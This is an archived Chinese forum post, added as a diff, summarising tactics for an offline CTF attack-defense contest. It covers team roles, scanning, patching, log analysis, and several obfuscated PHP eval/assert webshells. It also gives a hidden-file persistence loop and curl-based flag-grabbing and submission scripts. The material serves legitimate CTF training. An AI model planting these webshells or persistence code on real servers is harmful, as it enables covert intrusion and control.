@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>CTF线下攻防赛个人总结</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>CTF线下攻防赛个人总结</h1>
+
+<div class="meta">
+
+作者：RcoIl
+
+<br>
+
+发布时间：2017-07-04 23:14:24
+
+<br>
+
+浏览：27260
+
+&nbsp;&nbsp;
+
+评论：58
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">CTF线下攻防赛个人总结</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-07-04 23:14:24</span>
+<span class="meta_comments"><a href="articles-40843.html#comments">58</a></span>
+                        <span class="meta_author"><a href="members-profile-11301.html" title="RcoIl" rel="author" class="article-meta-data"><i class="fa fa-user"></i>RcoIl</a></span>
+                        <span class="meta_eyes">27260</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>首发于个人blog：<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Frcoil.me%2F2017%2F06%2FCTF%25E7%25BA%25BF%25E4%25B8%258B%25E8%25B5%259B%25E6%2580%25BB%25E7%25BB%2593%2F" target="_blank">http://rcoil.me/2017/06/CTF%E7%BA%BF%E4%B8%8B%E8%B5%9B%E6%80%BB%E7%BB%93/</a></p>
+<p>本着最后一次参加线下赛，这时间安排也是让人很无语。将这一份总结留给学弟他们，涨涨经验。</p>
+<hr>
+<p>一张常规的CTF线下攻防思维导图
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707042315cda976443f9eca49.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707042315cda976443f9eca49.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>SSH登陆</h2>
+<p>两三个人进行分工，一个粗略的看下web，有登陆口的话，就需要修改密码，将情况反馈给队友，让登陆ssh的小伙伴进行密码的修改，改成炒鸡复杂、然后将Web目录下载下来，上WAF、文件监控、端口扫描。将这几个工作分工好，顺序就像图上。</p>
+<p>tips：将下载下来的Web目录理一遍，看是否有可疑的文件夹，比如<code>bak</code>。
+依然记得有次比赛，有两台靶机，赛组提示弱口令。然后每一支队伍都奔着后台去了，结果有队伍在Web目录下发现了这个<code>bak</code>目录，打开发现是<code>phpmyadmin</code>，提示的弱口令是在这里用上。</p>
+<h2>网络拓扑</h2>
+<p>首先先理清好网络拓扑关系，节点与各链路之间的关联。这个需要下一步配合，要不然不知道对手在哪就GG。
+示例：
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17070423179d6a0bbc179c18cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17070423179d6a0bbc179c18cf.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>主机发现</h2>
+<p>如果是在同个C段，或者B段，均可以使用<code>RouterScan</code>进行对80端口扫描进行扫描得出，嫌麻烦的话，就用<a href="https://github.com/zer0h/httpscan" target="_blank">httpscan</a>这个小巧的脚本</p>
+<p>千万要记得扫端口，这很重要。用nmap也行，自己写的脚本或者网上找的也行。</p>
+<h2>预留后门</h2>
+<p>有的比赛环境，为了照顾比较菜的选手（此处举手），预留了一句话后门。将整个web目录下载到本地，使用hm.exe、D盾或者别的扫描工具可以扫描得出（如果预留）</p>
+<h2>黑盒测试</h2>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17070423187a791d97ae08ad78.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17070423187a791d97ae08ad78.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>防御及修复建议
+1.将所有的登陆口密码进行修改（炒鸡复杂）；
+2.将上传页面的action地址修改为<code>*</code>，（机智小能手！！）；
+3.反序列化和命令执行，就去seebug或其他的站点找补丁；
+4.待补充...</p>
+<h2>一句话</h2>
+<p>控制用的一句话木马，最好是需要菜刀配置的，这样做是为了不让别人轻易的利用你的一句话，要不然就只能等着别人用你的脚本捡分。
+简单举例：</p>
+<pre><code class="language-php">&lt;?php ($_=@$_GET[2]).@$_($_POST[1])?&gt;</code></pre>
+<p>连接方式：php?2=assert密码是1。
+献上我常用得一句话</p>
+<pre><code class="language-php">&lt;?php
+$a=chr(96^5);
+$b=chr(57^79);
+$c=chr(15^110);
+$d=chr(58^86);
+$e='($_REQUEST[C])';
+@assert($a.$b.$c.$d.$e);
+?&gt;</code></pre>
+<p>配置为<code>?b=))99(rhC(tseuqeR+lave</code></p>
+<pre><code class="language-php">&lt;?php
+    $sF="PCT4BA6ODSE_";$s21=strtolower($sF[4].$sF[5].$sF[9].$sF[10].$sF[6].$sF[3].$sF[11].$sF[8].$sF[10].$sF[1].$sF[7].$sF[8].$sF[10]);$s22=${strtoupper($sF[11].$sF[0].$sF[7].$sF[9].$sF[2])}['n985de9'];if(isset($s22)){eval($s21($s22));}
+?&gt;</code></pre>
+<p>配置填<code>n985de9=QGV2YWwoJF9QT1NUWzBdKTs=</code>
+连接密码:0（零）</p>
+<h2>权限维持</h2>
+<pre><code class="language-php">&lt;?php
+    set_time_limit(0);
+    ignore_user_abort(true);
+
+    $file = '.demo.php';
+    $shell = "&lt;?php phpinfo();?&gt;";
+
+    while(true){
+        file_put_contents($file, $shell);
+        system('chmod 777 .demo.php');
+
+        usleep(50);
+        }
+?&gt;</code></pre>
+<p>tips:<code>.demo.php</code>前面使用一个点，能很好的隐藏文件。
+想要结束这个进程，除了最暴力的重启服务之外，更为优雅的如下:</p>
+<pre><code class="language-php">&lt;?php
+while (1) {
+    $pid=1234;
+    @unlink('demo.php');
+    exec('kill -9 $pid');
+}
+?&gt;</code></pre>
+<p>先查看进程，查看对应的pid，再执行即可。</p>
+<h2>flag获取</h2>
+<p>上面的<code>$shell</code>内容看个人，线下赛可以直接使用<code>&lt;?php echo system("crul 10.0.0.2"); ?&gt;</code>之类的，只是说一个点，剩余的发挥空间由你们思考。
+最好能写一个批量上传的，结合批量访问。批量访问参考<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Frcoil.me%2F2017%2F05%2FPHP-%25E5%25AE%259A%25E6%2597%25B6%25E4%25BB%25BB%25E5%258A%25A1%2F" target="_blank">PHP-定时任务</a>
+或者</p>
+<pre><code class="language-bash">#!/bin/bash
+while true
+do
+    flag=$(curl 'http://172.16.4.42:800')
+    curl --cookie "PHPSESSID=21il7pum6i3781pumljhv578c1; xdgame_username=%E5%B0%8F%E7%BA%A2%E5%B8%BD" --data "key="${flag} "http://172.16.4.42/index.php/wargame/submit"
+    sleep 1s
+done</code></pre>
+<p>只有想不到，没有做不到。</p>
+<h2>日志分析</h2>
+<h3>日志分析的用途</h3>
+<ol>
+<li>感知可能正在发生的攻击，从而规避存在的安全风险</li>
+<li>应急响应，还原攻击者的攻击路径，从而挽回已经造成的损失</li>
+</ol>
+<h3>记录log脚本</h3>
+<p>这种脚本网上有很多。</p>
+<pre><code class="language-php">&lt;?php
+date_default_timezone_set('Asia/Shanghai');
+$ip       = $_SERVER["REMOTE_ADDR"]; //记录访问者的ip
+$filename = $_SERVER['PHP_SELF'];   //访问者要访问的文件名
+$parameter   = $_SERVER["QUERY_STRING"]; //访问者要请求的参数
+$time     =   date('Y-m-d H:i:s',time()); //访问时间
+$logadd = '来访时间：'.$time.'--&gt;'.'访问链接：'.'http://'.$ip.$filename.'?'.$parameter."\r\n";
+
+// log记录
+$fh = fopen("log.txt", "a");
+fwrite($fh, $logadd);
+fclose($fh);
+?&gt;</code></pre>
+<h3>日志分析工具</h3>
+<ol>
+<li>LogForensics 腾讯实验室
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fsecurity.tencent.com%2Findex.php%2Fopensource%2Fdetail%2F15" target="_blank">https://security.tencent.com/index.php/opensource/detail/15</a></li>
+<li>北风飘然@金乌网络安全实验室
+<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fwww.freebuf.com%2Fsectool%2F126698.html" target="_blank">http://www.freebuf.com/sectool/126698.html</a></li>
+<li>网络ID为piaox的安全从业人员：
+<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fwww.freebuf.com%2Fsectool%2F110644.html" target="_blank">http://www.freebuf.com/sectool/110644.html</a></li>
+<li>网络ID：SecSky
+<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fwww.freebuf.com%2Fsectool%2F8982.html" target="_blank">http://www.freebuf.com/sectool/8982.html</a></li>
+<li>网络ID：鬼魅羊羔<br>
+<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fwww.freebuf.com%2Farticles%2Fweb%2F96675.html" target="_blank">http://www.freebuf.com/articles/web/96675.html</a></li>
+</ol>
+<h2>CTF总结</h2>
+<h3>意义所在</h3>
+<p>首先，CTF题是信息安全得基本概念，攻防技术、技巧得浓缩和提炼。通过解题，会快速掌握题目中所包含得概念和技术点，而这些知识在真实得环境中可能比较分散，难以学习，高水平得CTF都是由业内专家命题，往往凝聚着他们多年积累出来的技能。</p>
+<p>其次，CTF题注重实际操作，并与基础理论知识相结合。每道CTF都需要实际动手才能找到答案，并且在比赛中经常要拼速度，这对攻防操作得能力会有极高的锻炼。除此之外，高质量得CTF题都没法直接使用现成工具解出，一般需要在理解基本原理的基础上，自己编写代码来求解，这个过程会加深和巩固计算机基础知识得理解。</p>
+<p>最后，CTF能够给不能层次的人在技术上带来提高。没有网络信息安全基础的学生通过CTF，建立了安全攻防的概念；有初步基础的学生，通过高质量赛题的实践练习，提升了实战能力；已经学有所成的学生，通过国际CTF大赛和国际强队比拼，开阔了视野。</p>
+<h3>不要为CTF而CTF</h3>
+<p>虽然ctf涉及到的知识点面非常的全面。但是在实际应用中，在自己所选择的方向上给予不了多大的帮助。
+只因为CTF环境太过于理想化（当然是我水平问题，做不来大的CTF赛题），因为总有方法可以拿到flag，在实操上，遇到瓶颈，要考虑的东西就多了。</p>
+<p>自评TCV:1</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/13/01_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11301.html"><span>RcoIl</span></a><span class="posts">15篇文章</span><span class="posts">414篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
